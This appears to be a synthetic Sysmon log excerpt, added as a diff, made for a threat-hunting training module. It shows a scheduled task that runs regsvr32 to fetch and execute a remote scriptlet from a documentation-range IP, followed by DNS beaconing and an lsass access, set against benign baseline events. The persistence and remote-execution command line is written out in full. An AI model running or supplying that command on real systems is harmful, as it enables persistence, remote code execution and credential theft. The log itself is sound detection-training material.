@@ -1,0 +1,67 @@
+# SYNTHETIC Sysmon excerpt — generated for TH-200 Module 03. NOT a real capture.
+# Fields trimmed for readability. Times UTC. EID 1=process create, 3=network,
+# 10=process access, 22=DNS query. Hosts: FIN-WS-04 (.44), FIN-WS-07 (.47),
+# FIN-WS-02 (.42), FIN-FS-01 (.10).
+
+# ---- FIN-WS-04 (10.20.5.44) --------------------------------------------------
+EID=1  UTC=2026-11-18T14:02:11Z  Host=FIN-WS-04  User=svc_backup
+  Image=C:\Windows\System32\schtasks.exe  ParentImage=C:\Windows\System32\cmd.exe
+  CommandLine=schtasks /create /tn "MsEdgeUpdateX" /sc minute /mo 30 /f
+    /tr "regsvr32.exe /s /n /u /i:http://198.51.100.77/u.sct scrobj.dll"
+  ParentCommandLine=cmd.exe /c ""
+
+EID=1  UTC=2026-11-18T14:30:04Z  Host=FIN-WS-04  User=svc_backup
+  Image=C:\Windows\System32\regsvr32.exe  ParentImage=C:\Windows\System32\svchost.exe
+  CommandLine=regsvr32.exe /s /n /u /i:http://198.51.100.77/u.sct scrobj.dll
+  ParentCommandLine=svchost.exe -k netsvcs -p -s Schedule
+
+EID=3  UTC=2026-11-18T14:30:05Z  Host=FIN-WS-04  User=svc_backup
+  Image=C:\Windows\System32\regsvr32.exe  Protocol=tcp  Initiated=true
+  SourceIp=10.20.5.44  DestinationIp=198.51.100.77  DestinationPort=80
+
+EID=22 UTC=2026-11-18T14:33:00Z  Host=FIN-WS-04  User=svc_backup
+  Image=C:\Windows\System32\regsvr32.exe
+  QueryName=cdn-msedge-update.example-cdn.net  QueryResults=198.51.100.77
+
+EID=22 UTC=2026-11-18T14:38:01Z  Host=FIN-WS-04  User=svc_backup
+  Image=C:\Windows\System32\regsvr32.exe
+  QueryName=cdn-msedge-update.example-cdn.net  QueryResults=198.51.100.77
+
+EID=22 UTC=2026-11-18T14:43:00Z  Host=FIN-WS-04  User=svc_backup
+  Image=C:\Windows\System32\regsvr32.exe
+  QueryName=cdn-msedge-update.example-cdn.net  QueryResults=198.51.100.77
+
+EID=22 UTC=2026-11-18T14:48:02Z  Host=FIN-WS-04  User=svc_backup
+  Image=C:\Windows\System32\regsvr32.exe
+  QueryName=cdn-msedge-update.example-cdn.net  QueryResults=198.51.100.77
+# (query repeats every ~5 min through 2026-11-18T23:50Z — 112 lookups total, see zeek-dns.log)
+
+EID=10 UTC=2026-11-18T15:07:22Z  Host=FIN-WS-04  User=svc_backup
+  SourceImage=C:\Users\svc_backup\AppData\Local\Temp\rs.tmp
+  TargetImage=C:\Windows\System32\lsass.exe  GrantedAccess=0x1410
+  CallTrace=UNKNOWN(...)+rs.tmp+0x...
+
+# ---- FIN-WS-07 (10.20.5.47) --------------------------------------------------
+# No schtasks/regsvr32 process events captured here (cmdline auditing gap before 10 Nov
+# does not apply — but EDR saw no such process create). DNS beacon to the same domain IS present:
+EID=22 UTC=2026-11-18T16:11:00Z  Host=FIN-WS-07  User=t.okafor
+  Image=C:\Windows\System32\svchost.exe
+  QueryName=cdn-msedge-update.example-cdn.net  QueryResults=198.51.100.77
+EID=22 UTC=2026-11-18T16:16:01Z  Host=FIN-WS-07  User=t.okafor
+  Image=C:\Windows\System32\svchost.exe
+  QueryName=cdn-msedge-update.example-cdn.net  QueryResults=198.51.100.77
+# (repeats ~every 5 min, 41 lookups; no corresponding regsvr32/process-create on this host)
+
+# ---- FIN-WS-02 (10.20.5.42) -- BASELINE / LIKELY BENIGN ----------------------
+EID=1  UTC=2026-11-17T09:14:50Z  Host=FIN-WS-02  User=a.lindqvist
+  Image=C:\Windows\System32\regsvr32.exe  ParentImage=C:\Program Files\Acme Updater\acmeupd.exe
+  CommandLine=regsvr32.exe /s "C:\Program Files\Acme Updater\plugins\acmehook.dll"
+  ParentCommandLine="C:\Program Files\Acme Updater\acmeupd.exe" --register
+# acmeupd.exe is the approved Acme Updater (code-signed, allow-listed). Local DLL, no network,
+# no /i: remote scriptlet. Appears on many finance hosts daily.
+
+# ---- FIN-FS-01 (10.20.5.10) -- BASELINE --------------------------------------
+EID=1  UTC=2026-11-18T02:00:02Z  Host=FIN-FS-01  User=svc_backup
+  Image=C:\Program Files\BackupAgent\bkagent.exe  ParentImage=C:\Windows\System32\services.exe
+  CommandLine="C:\Program Files\BackupAgent\bkagent.exe" --run-nightly
+# Expected nightly backup — svc_backup's documented, legitimate use.
